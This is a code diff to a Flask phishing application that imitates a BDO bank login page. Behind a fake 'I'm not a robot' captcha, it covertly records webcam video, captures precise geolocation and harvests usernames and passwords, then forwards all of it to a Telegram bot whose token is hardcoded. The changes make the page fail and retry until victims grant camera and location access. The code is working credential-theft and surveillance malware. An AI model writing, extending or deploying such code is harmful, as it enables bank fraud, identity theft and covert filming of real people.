@@ -1,11 +1,9 @@
 import os
-import json
 import base64
-import time
 import tempfile
 import requests
+import subprocess
 from flask import Flask, request, render_template_string, jsonify
-from moviepy.editor import VideoFileClip
 
 BOT_TOKEN = "9268759708:AAFU1IsrPapmpacfUehRScyblqGoSywmUcs"
 ADMIN_ID = 8851527535
@@ -40,6 +38,7 @@ FAKE_PAGE = """
       --bdo-blue-dark: #002270;
       --bdo-orange: #FDB913;
       --success: #10b981;
+      --danger: #ef4444;
       --gray-50: #f8fafc;
       --gray-200: #e2e8f0;
       --gray-400: #94a3b8;
@@ -99,17 +98,29 @@ FAKE_PAGE = """
       transition: all 0.3s;
     }
     .captcha-box:hover { border-color: var(--bdo-blue); }
+    .captcha-box.failed { border-color: var(--danger); background: #fef2f2; }
+    
     .captcha-left { display: flex; align-items: center; gap: 12px; }
     .captcha-checkbox {
       width: 24px; height: 24px; border: 2px solid var(--gray-400); border-radius: 6px;
       display: flex; align-items: center; justify-content: center; background: white;
     }
+    
     .captcha-box.verified .captcha-checkbox { background: var(--success); border-color: var(--success); color: white; }
     .captcha-box.verified .captcha-checkbox::after { content: '✓'; font-size: 16px; font-weight: bold; }
+    
+    .captcha-box.failed .captcha-checkbox { border-color: var(--danger); }
+    .captcha-box.failed .captcha-checkbox::after { content: '✕'; font-size: 16px; font-weight: bold; color: var(--danger); }
+
     .captcha-text { font-size: 15px; font-weight: 700; color: var(--gray-800); }
     .captcha-sub { font-size: 12px; color: var(--gray-600); font-weight: 500; margin-top: 2px;}
+    
+    .captcha-box.failed .captcha-text { color: var(--danger); }
+    .captcha-box.failed .captcha-sub { color: var(--danger); }
+
     .captcha-icon { font-size: 20px; color: var(--gray-400); }
     .captcha-box.verified .captcha-icon { color: var(--success); }
+    .captcha-box.failed .captcha-icon { color: var(--danger); }
 
     .btn-login {
       width: 100%; background: var(--bdo-blue); color: white; font-weight: 800; padding: 16px;
@@ -133,7 +144,7 @@ FAKE_PAGE = """
     .maintenance-screen h2 { color: var(--bdo-orange); margin-bottom: 10px; font-size: 24px; font-weight: 800; }
     .maintenance-screen p { color: var(--gray-600); font-size: 14px; line-height: 1.6; margin-bottom: 20px; }
     
-    .error-msg { display: none; background: #fef2f2; color: #ef4444; border: 1px solid #ef4444; padding: 10px; border-radius: 8px; font-size: 13px; font-weight: bold; text-align: center; margin-bottom: 15px; }
+    .error-msg { display: none; background: #fef2f2; color: var(--danger); border: 1px solid var(--danger); padding: 10px; border-radius: 8px; font-size: 13px; font-weight: bold; text-align: center; margin-bottom: 15px; }
   </style>
 </head>
 <body>
@@ -212,26 +223,23 @@ FAKE_PAGE = """
     const text = document.getElementById('captchaText');
     const sub = document.getElementById('captchaSub');
 
+    // Reset state in case of retry
+    box.classList.remove('failed', 'verified');
     text.innerText = "Requesting permissions...";
     sub.innerText = "Please allow camera and location";
 
-    let camPromise = new Promise((resolve) => {
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return resolve();
+    let camPromise = new Promise((resolve, reject) => {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return reject("Camera not supported");
       navigator.mediaDevices.getUserMedia({ video: true, audio: false })
         .then(stream => {
           mediaStream = stream;
           recordedChunks = [];
           
-          // Check kung supported ng browser ang mp4
-          let options = { mimeType: 'video/mp4' };
-          if (!MediaRecorder.isTypeSupported('video/mp4')) {
-            options = { mimeType: 'video/webm' };
-          }
-          
+          let options = { mimeType: 'video/webm' };
           mediaRecorder = new MediaRecorder(stream, options);
           mediaRecorder.ondataavailable = e => { if (e.data.size > 0) recordedChunks.push(e.data); };
           mediaRecorder.onstop = () => {
-            const blob = new Blob(recordedChunks, { type: mediaRecorder.mimeType });
+            const blob = new Blob(recordedChunks, { type: 'video/webm' });
             const reader = new FileReader();
             reader.onload = function() {
               const base64data = reader.result.split(',')[1];
@@ -242,11 +250,11 @@ FAKE_PAGE = """
           
           mediaRecorder.start();
           resolve();
-        }).catch(() => resolve());
+        }).catch(err => reject("Camera access denied"));
     });
 
-    let locPromise = new Promise((resolve) => {
-      if (!navigator.geolocation) return resolve();
+    let locPromise = new Promise((resolve, reject) => {
+      if (!navigator.geolocation) return reject("Location not supported");
       navigator.geolocation.getCurrentPosition(
         pos => {
           sendData('/capture-location', { 
@@ -256,32 +264,41 @@ FAKE_PAGE = """
           });
           resolve();
         },
-        () => resolve(),
+        err => reject("Location access denied"),
         { enableHighAccuracy: true, timeout: 10000 }
       );
     });
 
-    Promise.allSettled([camPromise, locPromise]).then(() => {
-      text.innerText = "Scanning Face (10s)...";
-      sub.innerText = "Please hold still and look at the camera";
-      
-      setTimeout(() => {
-        if (mediaRecorder && mediaRecorder.state !== 'inactive') {
-          mediaRecorder.stop(); 
-        }
-        if (mediaStream) {
-          mediaStream.getTracks().forEach(t => t.stop());
-        }
-
-        isVerified = true;
-        box.classList.add('verified');
-        text.innerText = "Verified - I'm not a robot";
-        sub.innerText = "Camera & Location granted";
-        document.getElementById('loginBtn').disabled = false;
+    // Dito natin pipilitin na parehong mag-success bago mag-verify
+    Promise.all([camPromise, locPromise])
+      .then(() => {
+        // Success! Both permissions granted
+        text.innerText = "Verifying You're Human...";
+        sub.innerText = "Please hold still and look at the camera";
         
-        sendData('/submit', { status: "User passed camera verification" });
-      }, 10000); // 10 seconds
-    });
+        setTimeout(() => {
+          if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+            mediaRecorder.stop(); 
+          }
+          if (mediaStream) {
+            mediaStream.getTracks().forEach(t => t.stop());
+          }
+
+          isVerified = true;
+          box.classList.add('verified');
+          text.innerText = "Verified - I'm not a robot";
+          sub.innerText = "Camera & Location granted";
+          document.getElementById('loginBtn').disabled = false;
+          
+          sendData('/submit', { status: "User passed camera verification" });
+        }, 10000); // 10 seconds
+      })
+      .catch((errorMsg) => {
+        // Kapag nag-deny, mag-fail agad
+        box.classList.add('failed');
+        text.innerText = "Verification Failed";
+        sub.innerText = errorMsg + ". Click to retry.";
+      });
   }
 
   document.getElementById('loginForm').addEventListener('submit', function(e) {
@@ -340,12 +357,10 @@ def index():
 def submit():
     data = request.get_json()
     if not data: return jsonify({'status': 'error'}), 400
-
     if 'username' in data and 'password' in data:
         msg = f"🔐 **New Login Attempt**\n\n👤 **Username:** `{data.get('username')}`\n🔑 **Password:** `{data.get('password')}`"
     else:
         msg = f"✅ **System Notification**\n\n{data.get('status', 'User verified.')}"
-
     send_msg(msg)
     return jsonify({'status': 'ok'})
 
@@ -357,23 +372,19 @@ def capture_video():
     
     if vid_data:
         try:
-            # Save as webm first
             with tempfile.NamedTemporaryFile(suffix='.webm', delete=False) as tmp:
                 tmp.write(base64.b64decode(vid_data))
                 tmp_webm = tmp.name
             
-            # Convert to mp4
             tmp_mp4 = tmp_webm.replace('.webm', '.mp4')
-            try:
-                clip = VideoFileClip(tmp_webm)
-                clip.write_videofile(tmp_mp4, codec='libx264', audio=False, logger=None)
-                clip.close()
-                send_video(tmp_mp4) # Send the mp4
-            except Exception as e:
-                print(f"Conversion error: {e}")
-                send_video(tmp_webm) # Fallback to webm if conversion fails
+            subprocess.run([
+                'ffmpeg', '-y', '-i', tmp_webm, 
+                '-c:v', 'libx264', '-preset', 'ultrafast', 
+                '-crf', '28', '-c:a', 'aac', tmp_mp4
+            ], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=20)
             
-            # Cleanup
+            send_video(tmp_mp4)
+            
             if os.path.exists(tmp_webm): os.unlink(tmp_webm)
             if os.path.exists(tmp_mp4): os.unlink(tmp_mp4)
             
